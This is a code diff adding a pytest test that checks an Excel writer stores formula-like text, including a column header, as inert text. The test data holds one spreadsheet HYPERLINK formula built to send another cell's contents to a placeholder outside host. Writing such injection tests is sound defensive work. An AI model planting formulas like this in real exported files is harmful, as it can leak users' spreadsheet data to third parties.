@@ -62,6 +62,24 @@ def test_write_each_format(tmp_path: Path) -> None:
     assert records[0]["date"].startswith("2024-01-01T00:00:00")
 
 
+def test_excel_keeps_formula_text_inert(tmp_path: Path) -> None:
+    """Text that starts with ``=`` is stored as text, in cells and headers."""
+    import openpyxl
+
+    link = '=HYPERLINK("https://example.invalid/?q="&B2,"open")'
+    frame = pd.DataFrame({"=1+1": [link, "plain"], "value": [1.5, 2.0]})
+    path = io.write_frame(frame, tmp_path / "a.xlsx")
+    sheet = openpyxl.load_workbook(path)["data"]
+    cells = [cell for row in sheet.iter_rows() for cell in row]
+    assert "f" not in {cell.data_type for cell in cells}
+    assert sheet["A1"].value == "=1+1"
+    assert sheet["A2"].value == link
+    assert sheet["B2"].data_type == "n"
+    back = pd.read_excel(path, sheet_name="data")
+    assert back["=1+1"].tolist() == [link, "plain"]
+    assert back["value"].tolist() == [1.5, 2.0]
+
+
 def test_write_explicit_format(tmp_path: Path) -> None:
     """An explicit format overrides the extension."""
     path = io.write_frame(_frame(), tmp_path / "a.dat", "json")
